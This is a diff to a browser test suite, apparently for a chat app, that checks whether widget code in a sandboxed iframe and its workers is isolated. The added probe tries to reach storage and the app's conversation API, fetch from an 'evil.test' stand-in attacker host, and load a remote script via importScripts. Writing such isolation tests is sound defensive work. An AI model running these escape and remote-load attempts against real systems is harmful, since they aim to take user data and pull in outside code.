@@ -103,6 +103,19 @@ ANSWERS = {'mean vs median?': REPLY, 'plain?': 'Just text, nothing to run.', 'sl
 FAKE = ("window.__asked=0;const ANS=%s;window.fakeLLM={use:async(n)=>n!=='sample'?null:async(input,opts)=>{window.__asked++;const q=JSON.stringify(input);"
         "const k=Object.keys(ANS).sort((a,b)=>q.lastIndexOf(b)-q.lastIndexOf(a))[0];const out=ANS[k];opts.onText&&opts.onText({text:out});return {text:out,truncated:false}}};") % json.dumps(ANSWERS)
 STARTED = "[...document.querySelectorAll('.pane[data-tid=main] .wg-box')].length===4&&[...document.querySelectorAll('.pane[data-tid=main] .wg-box')].every(b=>!b.classList.contains('wg-wait'))"
+# run inside the engine's frame: everything code that escaped QuickJS could try
+ESCAPE_PROBE = r"""async () => {
+  const r = { origin: self.origin };
+  try { localStorage.length; r.storage = 'open'; } catch (e) { r.storage = 'blocked'; }
+  try { await fetch('/api/store/convs'); r.api = 'reached'; } catch (e) { r.api = 'blocked'; }
+  try { await fetch('https://evil.test/from-frame'); r.out = 'reached'; } catch (e) { r.out = 'blocked'; }
+  const src = "(async()=>{const o={};try{await fetch(new URL('/api/store/convs',location.origin==='null'?'http://x/':location.href));o.api='reached'}catch(e){o.api='blocked'}" +
+    "try{await fetch('https://evil.test/from-worker');o.out='reached'}catch(e){o.out='blocked'}" +
+    "try{importScripts('https://evil.test/s.js');o.imp='reached'}catch(e){o.imp='blocked'}" +
+    "try{await new Promise((ok,no)=>{const q=indexedDB.open('x');q.onsuccess=ok;q.onerror=no});o.idb='open'}catch(e){o.idb='blocked'}postMessage(o)})()";
+  r.worker = await new Promise((res) => { const w = new Worker(URL.createObjectURL(new Blob([src]))); w.onmessage = (e) => res(e.data); w.onerror = () => res('worker error'); setTimeout(() => res('timeout'), 5000); });
+  return r;
+}"""
 fails = []
 def check(name, ok, detail=''):
     print(('ok   ' if ok else 'FAIL ') + name, '' if ok else detail)
@@ -282,6 +295,18 @@ async def main():
         await pg.locator('.dg-side [data-dg=x]').click()
         await soon(pg, "()=>!document.querySelector('.dg-side')&&/clicked 2/.test(document.querySelector('.pane[data-tid=main] .wg-box button[data-click=more]')?.textContent||'')", timeout=10000)
         check('docked, then the reply redrawn: closing the panel keeps what was done in it', True)
+
+        # ---- in depth: the engine runs in a sandboxed frame with an opaque origin and no network. What code that broke
+        # out of QuickJS would find there (and in a worker started there): nothing of Digress's, and no way out.
+        fr = await pg.evaluate("(()=>{const f=document.querySelector('iframe.wg-frame');return f&&[f.getAttribute('sandbox'),f.src]})()")
+        check('the engine runs in a frame sandboxed without allow-same-origin', fr and fr[0] == 'allow-scripts' and fr[1].endswith('/widget-frame.html'), fr)
+        frame = next(f for f in pg.frames if f.url.endswith('widget-frame.html'))
+        inside = await frame.evaluate(ESCAPE_PROBE)
+        check('…whose origin is opaque: no storage, no cookies, no Digress API', inside.get('origin') == 'null' and inside.get('storage') == 'blocked' and inside.get('api') == 'blocked', inside)
+        # (judged by what reached the attacker site: this test's router refuses it, so a fetch fails either way)
+        check('…and no way out to another site', inside.get('out') == 'blocked' and not any('from-frame' in u for u in evil), [inside, evil])
+        check('…nor from a worker started there (it inherits the frame’s policy): no fetch, importScripts or IndexedDB',
+              inside.get('worker') == {'api': 'blocked', 'out': 'blocked', 'imp': 'blocked', 'idb': 'blocked'} and not any('from-worker' in u or '/s.js' in u for u in evil), [inside, evil])
 
         check('nothing reached the attacker site, or this server from a widget’s markup', not evil, evil)
         await pg.screenshot(path=OUT + '/widgets.png')
